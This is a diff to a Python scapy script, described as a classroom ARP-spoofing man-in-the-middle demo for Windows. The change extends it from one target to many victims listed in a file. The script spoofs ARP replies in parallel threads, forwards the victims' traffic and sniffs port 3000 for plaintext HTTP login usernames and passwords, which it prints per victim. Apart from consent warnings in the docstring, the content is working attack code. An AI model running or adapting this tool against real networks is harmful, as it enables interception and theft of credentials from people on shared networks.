@@ -3,7 +3,7 @@
 Classroom ARP-spoofing MITM demo (Windows).
 
 Use ONLY on a private network you own or have explicit written permission
-to test, against a machine that has consented to the demo. Do not run this
+to test, against machines that have consented to the demo. Do not run this
 against networks or devices you do not control.
 
 Requirements:
@@ -13,7 +13,7 @@ Requirements:
 
 Interface selection:
   By default the script auto-picks a physical WiFi/wireless adapter whose
-  IPv4 address is on the same /24 as the victim IP, explicitly skipping
+  IPv4 address is on the same /24 as the gateway IP, explicitly skipping
   virtual adapters (VirtualBox/VMware, VPN, Bluetooth, loopback, generic
   "miniport" entries). Use --iface to force a specific adapter by its
   friendly name (e.g. "Wi-Fi") or its driver description (e.g.
@@ -22,26 +22,41 @@ Interface selection:
   before any ARP traffic is sent.
 
 Usage:
-  python sniff.py <victim_lan_ip> <gateway_lan_ip> [--iface "Wi-Fi"]
-  python sniff.py <victim_lan_ip> <gateway_lan_ip> --dry-run   # preview only, sends nothing
+  python sniff.py --victims-file victims.txt <gateway_lan_ip> [--iface "Wi-Fi"]
+  python sniff.py --victims-file victims.txt <gateway_lan_ip> --dry-run   # preview only, sends nothing
+
+Victims file format:
+  Plain text, one IP address per line. Blank lines and lines starting with
+  '#' are treated as comments and ignored. See victims.txt for an example.
 
 What it does:
   1. Selects a network interface (auto-detected or via --iface) and passes
      it explicitly to every ARP/sniff call, so MAC resolution, spoofing,
      and sniffing all happen on the same real adapter instead of scapy's
      own routing-table guess.
-  2. Resolves the victim's and gateway's MAC addresses.
-  3. Enables IP forwarding on that interface so the victim's traffic keeps
+  2. Reads the victims file and resolves the MAC address of every listed
+     victim IP (plus the gateway's). Any victim that fails to resolve
+     (device offline) is skipped with a warning instead of blocking the
+     rest, and a summary table of every listed IP's resolution status is
+     printed before any spoofing starts.
+  3. Enables IP forwarding on that interface so victims' traffic keeps
      flowing to the internet while it's being routed through us.
-  4. Continuously sends spoofed ARP replies to the victim ("the gateway is
-     at my MAC") and to the gateway ("the victim is at my MAC"), so traffic
-     between them passes through this machine.
-  5. Sniffs traffic to/from the victim on TCP port 3000 and tries to parse
-     it as an HTTP POST login. If the bytes on port 3000 don't parse as
-     HTTP (e.g. they're an encrypted VPN tunnel payload), it prints the raw
-     hex instead, labeled "non-HTTP or encrypted data".
-  6. On Ctrl+C, restores the real ARP mappings on both hosts and disables
-     IP forwarding again, so the victim's connection is left working.
+  4. Starts one spoofing thread per successfully-resolved victim, all
+     running concurrently from this single process. Each thread
+     continuously sends spoofed ARP replies to its victim ("the gateway is
+     at my MAC") and to the gateway ("this victim is at my MAC"), so
+     traffic between them passes through this machine.
+  5. Sniffs traffic to/from any resolved victim on TCP port 3000 and tries
+     to parse it as an HTTP POST login. If the bytes on port 3000 don't
+     parse as HTTP (e.g. they're an encrypted VPN tunnel payload), it
+     prints the raw hex instead, labeled "non-HTTP or encrypted data".
+     Every printed line is prefixed with the victim IP it came from, so
+     multiple victims' traffic stays distinguishable in one scrolling
+     output.
+  6. On Ctrl+C, attempts to restore the real ARP mappings for EVERY
+     successfully-spoofed victim (logging each restoration's success or
+     failure individually) and disables IP forwarding again, so victims'
+     connections are left working.
 """
 
 import argparse
@@ -53,9 +68,10 @@ import sys
 import threading
 import time
 from datetime import datetime
+from functools import partial
 from urllib.parse import parse_qs
 
-from scapy.all import ARP, TCP, Ether, Raw, get_if_hwaddr, sendp, sniff, srp1
+from scapy.all import ARP, IP, TCP, Ether, Raw, get_if_hwaddr, sendp, sniff, srp1
 from scapy.arch.windows import get_windows_if_list
 
 PORT = 3000
@@ -158,7 +174,7 @@ def find_iface_by_hint(hint):
     return substring_matches
 
 
-def auto_select_iface(victim_ip):
+def auto_select_iface(target_ip):
     ranked = []
     for c in get_windows_if_list():
         text = f"{c.get('name', '')} {c.get('description', '')}".lower()
@@ -174,9 +190,38 @@ def auto_select_iface(victim_ip):
     ranked.sort(key=lambda pair: pair[0])
 
     for _, c in ranked:
-        if any(in_same_24(addr, victim_ip) for addr in iface_ipv4s(c)):
+        if any(in_same_24(addr, target_ip) for addr in iface_ipv4s(c)):
             return c
     return None
+
+
+def read_victims_file(path):
+    """Parse a victims file: one IP per line, blank lines and '#' comments ignored.
+    Returns an ordered, de-duplicated list of syntactically valid IPv4 strings."""
+    try:
+        with open(path, "r", encoding="utf-8") as f:
+            lines = f.readlines()
+    except OSError as e:
+        print(f"ERROR: could not read victims file '{path}': {e}")
+        sys.exit(1)
+
+    seen = set()
+    ips = []
+    for lineno, raw_line in enumerate(lines, start=1):
+        line = raw_line.strip()
+        if not line or line.startswith("#"):
+            continue
+        try:
+            ipaddress.IPv4Address(line)
+        except ValueError:
+            print(f"WARNING: skipping invalid IP on line {lineno} of '{path}': {line!r}")
+            continue
+        if line in seen:
+            print(f"WARNING: duplicate victim IP on line {lineno} of '{path}': {line!r} (already listed)")
+            continue
+        seen.add(line)
+        ips.append(line)
+    return ips
 
 
 def get_mac(ip, iface, retries=5, timeout=1):
@@ -221,7 +266,7 @@ def restore(target_ip, target_mac, real_ip, real_mac, attacker_mac, iface):
 def spoof_loop(victim_ip, victim_mac, gateway_ip, gateway_mac, attacker_mac, iface):
     while not stop_event.is_set():
         spoof(victim_ip, victim_mac, gateway_ip, attacker_mac, iface)   # tell victim: "I am the gateway"
-        spoof(gateway_ip, gateway_mac, victim_ip, attacker_mac, iface)  # tell gateway: "I am the victim"
+        spoof(gateway_ip, gateway_mac, victim_ip, attacker_mac, iface)  # tell gateway: "I am this victim"
         stop_event.wait(SPOOF_INTERVAL)
 
 
@@ -237,9 +282,15 @@ def try_parse_http(raw_bytes):
     return None
 
 
-def handle_packet(pkt):
+def handle_packet(pkt, victim_ips):
     if not (pkt.haslayer(TCP) and pkt.haslayer(Raw)):
         return
+
+    if pkt.haslayer(IP):
+        src, dst = pkt[IP].src, pkt[IP].dst
+        victim_ip = src if src in victim_ips else (dst if dst in victim_ips else f"{src}->{dst}")
+    else:
+        victim_ip = "unknown"
 
     raw = bytes(pkt[Raw].load)
     ts = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
@@ -247,7 +298,7 @@ def handle_packet(pkt):
 
     if http_text is None:
         preview = raw[:128].hex()
-        print(f"[{ts}] non-HTTP or encrypted data ({len(raw)} bytes): {preview}")
+        print(f"[{victim_ip}] [{ts}] non-HTTP or encrypted data ({len(raw)} bytes): {preview}")
         return
 
     if http_text.startswith("POST") and "\r\n\r\n" in http_text:
@@ -256,25 +307,33 @@ def handle_packet(pkt):
         username = fields.get("username", [None])[0]
         password = fields.get("password", [None])[0]
         if username or password:
-            print(f"[{ts}] CAPTURED PLAINTEXT LOGIN username={username} password={password}")
+            print(f"[{victim_ip}] [{ts}] CAPTURED PLAINTEXT LOGIN username={username} password={password}")
             return
 
     first_line = http_text.split("\r\n", 1)[0]
-    print(f"[{ts}] plaintext HTTP: {first_line}")
+    print(f"[{victim_ip}] [{ts}] plaintext HTTP: {first_line}")
 
 
-def cleanup(victim_ip, victim_mac, gateway_ip, gateway_mac, attacker_mac, iface_name, scapy_iface, spoof_thread=None):
+def build_bpf_filter(victim_ips):
+    clause = " or ".join(f"host {ip}" for ip in victim_ips)
+    return f"tcp port {PORT} and ({clause})"
+
+
+def cleanup(victims, gateway_ip, gateway_mac, attacker_mac, iface_name, scapy_iface, spoof_threads=None):
     print("\n[*] Stopping ARP spoofing and restoring real ARP mappings...")
     stop_event.set()
-    if spoof_thread is not None:
-        spoof_thread.join(timeout=SPOOF_INTERVAL + 2)
+    for t in spoof_threads or []:
+        t.join(timeout=SPOOF_INTERVAL + 2)
 
-    try:
-        restore(victim_ip, victim_mac, gateway_ip, gateway_mac, attacker_mac, scapy_iface)
-        restore(gateway_ip, gateway_mac, victim_ip, victim_mac, attacker_mac, scapy_iface)
+    for victim_ip, victim_mac in victims.items():
+        try:
+            restore(victim_ip, victim_mac, gateway_ip, gateway_mac, attacker_mac, scapy_iface)
+            restore(gateway_ip, gateway_mac, victim_ip, victim_mac, attacker_mac, scapy_iface)
+            print(f"[*] Restored ARP mapping for {victim_ip}: OK")
+        except Exception as e:
+            print(f"WARNING: failed to restore ARP mapping for {victim_ip}: {e}")
+    if victims:
         time.sleep(1)
-    except Exception as e:
-        print(f"WARNING: failed to fully restore ARP mappings: {e}")
 
     print("[*] Disabling IP forwarding...")
     try:
@@ -282,14 +341,14 @@ def cleanup(victim_ip, victim_mac, gateway_ip, gateway_mac, attacker_mac, iface_
     except Exception as e:
         print(f"WARNING: failed to disable IP forwarding: {e}")
 
-    print("[*] Cleanup complete. The victim's connection should be back to normal.")
-    print("    (If it still looks wrong, have the victim machine run 'arp -d *'.)")
+    print("[*] Cleanup complete. Victims' connections should be back to normal.")
+    print("    (If any still look wrong, have that device run 'arp -d *'.)")
 
 
-def dry_run(selected, victim_ip, gateway_ip):
+def dry_run(selected, victim_ips, gateway_ip):
     attacker_mac = "AA:AA:AA:AA:AA:AA"
-    victim_mac = "BB:BB:BB:BB:BB:BB"
     gateway_mac = "CC:CC:CC:CC:CC:CC"
+    placeholder_victim_mac = "BB:BB:BB:BB:BB:BB"
     # Display-only: the real run uses selected["name"] unstripped for netsh/scapy,
     # since that's the literal identifier Windows registered.
     iface_name = clean_text(selected.get("name"))
@@ -299,34 +358,39 @@ def dry_run(selected, victim_ip, gateway_ip):
     print("=" * 70)
     print("[*] Placeholder MACs shown below; a real run resolves these via ARP.")
     print(f"    Attacker MAC : {attacker_mac}")
-    print(f"    Victim  {victim_ip:15s} -> {victim_mac}")
     print(f"    Gateway {gateway_ip:15s} -> {gateway_mac}")
+    print()
+    print(f"[*] Victims file lists {len(victim_ips)} candidate IP(s):")
+    for ip in victim_ips:
+        print(f"    Victim  {ip:15s} -> {placeholder_victim_mac}")
     print()
     print(f'[dry-run] Would run: netsh interface ipv4 set interface "{iface_name}" forwarding=enabled')
     print()
-    print(f"[dry-run] Would send these spoofed ARP replies every {SPOOF_INTERVAL}s until Ctrl+C:")
-    print(
-        f"    ARP is-at -> dst_ip={victim_ip:15s} dst_mac={victim_mac}  "
-        f"claims src_ip={gateway_ip:15s} is-at src_mac={attacker_mac}"
-        "   (tells VICTIM: gateway is at attacker's MAC)"
-    )
-    print(
-        f"    ARP is-at -> dst_ip={gateway_ip:15s} dst_mac={gateway_mac}  "
-        f"claims src_ip={victim_ip:15s} is-at src_mac={attacker_mac}"
-        "   (tells GATEWAY: victim is at attacker's MAC)"
-    )
+    print(f"[dry-run] Would send these spoofed ARP replies every {SPOOF_INTERVAL}s per victim until Ctrl+C:")
+    for ip in victim_ips:
+        print(
+            f"    ARP is-at -> dst_ip={ip:15s} dst_mac={placeholder_victim_mac}  "
+            f"claims src_ip={gateway_ip:15s} is-at src_mac={attacker_mac}"
+            "   (tells VICTIM: gateway is at attacker's MAC)"
+        )
+        print(
+            f"    ARP is-at -> dst_ip={gateway_ip:15s} dst_mac={gateway_mac}  "
+            f"claims src_ip={ip:15s} is-at src_mac={attacker_mac}"
+            "   (tells GATEWAY: this victim is at attacker's MAC)"
+        )
     print()
-    print(f"[dry-run] Would sniff with BPF filter: tcp port {PORT} and host {victim_ip}")
+    print(f"[dry-run] Would sniff with BPF filter: {build_bpf_filter(victim_ips) if victim_ips else '(no victims)'}")
     print()
-    print("[dry-run] On Ctrl+C, would send these restoring ARP replies:")
-    print(
-        f"    ARP is-at -> dst_ip={victim_ip:15s} dst_mac={victim_mac}  "
-        f"restores src_ip={gateway_ip:15s} is-at src_mac={gateway_mac}"
-    )
-    print(
-        f"    ARP is-at -> dst_ip={gateway_ip:15s} dst_mac={gateway_mac}  "
-        f"restores src_ip={victim_ip:15s} is-at src_mac={victim_mac}"
-    )
+    print("[dry-run] On Ctrl+C, would send these restoring ARP replies per victim:")
+    for ip in victim_ips:
+        print(
+            f"    ARP is-at -> dst_ip={ip:15s} dst_mac={placeholder_victim_mac}  "
+            f"restores src_ip={gateway_ip:15s} is-at src_mac={gateway_mac}"
+        )
+        print(
+            f"    ARP is-at -> dst_ip={gateway_ip:15s} dst_mac={gateway_mac}  "
+            f"restores src_ip={ip:15s} is-at src_mac={placeholder_victim_mac}"
+        )
     print()
     print(f'[dry-run] Would run: netsh interface ipv4 set interface "{iface_name}" forwarding=disabled')
     print()
@@ -337,7 +401,12 @@ def main():
     parser = argparse.ArgumentParser(
         description="Classroom ARP-spoofing MITM demo. Authorized/consented private networks only."
     )
-    parser.add_argument("victim_ip", help="LAN IP address of the victim/demo machine")
+    parser.add_argument(
+        "--victims-file",
+        required=True,
+        help="Path to a text file listing victim LAN IPs, one per line "
+        "(blank lines and lines starting with '#' are ignored as comments)",
+    )
     parser.add_argument("gateway_ip", help="LAN IP address of the router/gateway")
     parser.add_argument(
         "--iface",
@@ -350,6 +419,11 @@ def main():
         help="Print what ARP spoofing and cleanup would do, without sending any packets or changing network settings",
     )
     args = parser.parse_args()
+
+    victim_ips = read_victims_file(args.victims_file)
+    if not victim_ips:
+        print(f"ERROR: no valid victim IPs found in '{args.victims_file}'.")
+        sys.exit(1)
 
     if args.iface:
         matches = find_iface_by_hint(args.iface)
@@ -364,19 +438,19 @@ def main():
             sys.exit(1)
         selected = matches[0]
         addrs = iface_ipv4s(selected)
-        if not any(in_same_24(a, args.victim_ip) for a in addrs):
+        if not any(in_same_24(a, args.gateway_ip) for a in addrs):
             shown = ", ".join(str(a) for a in addrs) or "none"
             print(
                 f"WARNING: interface ({iface_label(selected)}) has IPv4 address(es) [{shown}], which "
-                f"doesn't look like victim {args.victim_ip}'s /24 subnet. Continuing anyway since "
+                f"doesn't look like gateway {args.gateway_ip}'s /24 subnet. Continuing anyway since "
                 "--iface was explicit, but MAC resolution may fail."
             )
     else:
-        selected = auto_select_iface(args.victim_ip)
+        selected = auto_select_iface(args.gateway_ip)
         if selected is None:
             print(
                 f"ERROR: could not auto-select a physical network interface on the same /24 subnet "
-                f"as victim {args.victim_ip}. Pick one explicitly with --iface. Known interfaces:"
+                f"as gateway {args.gateway_ip}. Pick one explicitly with --iface. Known interfaces:"
             )
             print_all_interfaces()
             sys.exit(1)
@@ -390,19 +464,27 @@ def main():
     print(f"    Description        : {clean_text(selected.get('description'))}")
     print(f"    IPv4 address(es)   : {', '.join(iface_ips) if iface_ips else '(none found)'}")
 
-    try:
-        victim_addr = ipaddress.IPv4Address(args.victim_ip)
-    except ValueError:
-        victim_addr = None
-    if victim_addr is not None and victim_addr in iface_ipv4s(selected):
-        print(
-            "ERROR: Victim IP matches this machine's own IP — ARP spoofing requires a "
-            "SEPARATE physical device as the victim, not this machine itself."
-        )
+    own_ips = set(iface_ipv4s(selected))
+    usable_victim_ips = []
+    for ip in victim_ips:
+        try:
+            addr = ipaddress.IPv4Address(ip)
+        except ValueError:
+            addr = None
+        if addr is not None and addr in own_ips:
+            print(
+                f"WARNING: victim {ip} matches this machine's own IP — ARP spoofing requires a "
+                "SEPARATE physical device as the victim, not this machine itself. Skipping."
+            )
+            continue
+        usable_victim_ips.append(ip)
+
+    if not usable_victim_ips:
+        print("ERROR: no usable victim IPs remain after filtering out this machine's own IP(s).")
         sys.exit(1)
 
     if args.dry_run:
-        dry_run(selected, args.victim_ip, args.gateway_ip)
+        dry_run(selected, usable_victim_ips, args.gateway_ip)
         return
 
     if not is_admin():
@@ -414,18 +496,34 @@ def main():
     scapy_iface = selected.get("name")
     iface_name = scapy_iface
 
-    print("[*] Resolving MAC addresses (victim and gateway must be online)...")
-
-    victim_mac = get_mac(args.victim_ip, scapy_iface)
-    if not victim_mac:
-        print(f"ERROR: could not resolve MAC address for victim {args.victim_ip}.")
-        print(f"    (ARP request was sent on interface: {scapy_iface})")
-        sys.exit(1)
+    print("[*] Resolving MAC addresses (gateway and victims must be online)...")
 
     gateway_mac = get_mac(args.gateway_ip, scapy_iface)
     if not gateway_mac:
         print(f"ERROR: could not resolve MAC address for gateway {args.gateway_ip}.")
         print(f"    (ARP request was sent on interface: {scapy_iface})")
+        sys.exit(1)
+
+    resolved = {}
+    statuses = {}
+    for ip in usable_victim_ips:
+        mac = get_mac(ip, scapy_iface)
+        if mac:
+            resolved[ip] = mac
+            statuses[ip] = mac
+        else:
+            print(f"WARNING: could not resolve MAC for victim {ip} (device appears offline) — skipping.")
+            statuses[ip] = "OFFLINE - skipped"
+
+    print("-" * 70)
+    print(f"{'VICTIM IP':15s} STATUS")
+    print("-" * 70)
+    for ip in usable_victim_ips:
+        print(f"{ip:15s} {statuses[ip]}")
+    print("-" * 70)
+
+    if not resolved:
+        print("ERROR: none of the victim IPs resolved to a MAC address; nothing to spoof.")
         sys.exit(1)
 
     try:
@@ -434,30 +532,35 @@ def main():
         my_mac = selected.get("mac", "unknown")
 
     print(f"[*] Attacker MAC : {my_mac}")
-    print(f"[*] Victim  {args.victim_ip:15s} -> {victim_mac}")
     print(f"[*] Gateway {args.gateway_ip:15s} -> {gateway_mac}")
 
-    spoof_thread = None
+    spoof_threads = []
     try:
-        print("[*] Enabling IP forwarding so the victim's internet keeps working...")
+        print("[*] Enabling IP forwarding so victims' internet keeps working...")
         set_ip_forwarding(iface_name, True)
 
-        spoof_thread = threading.Thread(
-            target=spoof_loop,
-            args=(args.victim_ip, victim_mac, args.gateway_ip, gateway_mac, my_mac, scapy_iface),
-            daemon=True,
+        for victim_ip, victim_mac in resolved.items():
+            t = threading.Thread(
+                target=spoof_loop,
+                args=(victim_ip, victim_mac, args.gateway_ip, gateway_mac, my_mac, scapy_iface),
+                daemon=True,
+            )
+            spoof_threads.append(t)
+            t.start()
+
+        print(f"[*] ARP spoofing started for {len(resolved)} victim(s); their traffic should now route through this machine.")
+        print(f"[*] Sniffing traffic to/from [{', '.join(resolved.keys())}] on port {PORT}... (Ctrl+C to stop)\n")
+
+        sniff(
+            filter=build_bpf_filter(resolved.keys()),
+            prn=partial(handle_packet, victim_ips=set(resolved.keys())),
+            store=False,
+            iface=scapy_iface,
         )
-        spoof_thread.start()
-
-        print("[*] ARP spoofing started; victim traffic should now route through this machine.")
-        print(f"[*] Sniffing traffic to/from {args.victim_ip} on port {PORT}... (Ctrl+C to stop)\n")
-
-        bpf_filter = f"tcp port {PORT} and host {args.victim_ip}"
-        sniff(filter=bpf_filter, prn=handle_packet, store=False, iface=scapy_iface)
     except KeyboardInterrupt:
         pass
     finally:
-        cleanup(args.victim_ip, victim_mac, args.gateway_ip, gateway_mac, my_mac, iface_name, scapy_iface, spoof_thread)
+        cleanup(resolved, args.gateway_ip, gateway_mac, my_mac, iface_name, scapy_iface, spoof_threads)
 
 
 if __name__ == "__main__":
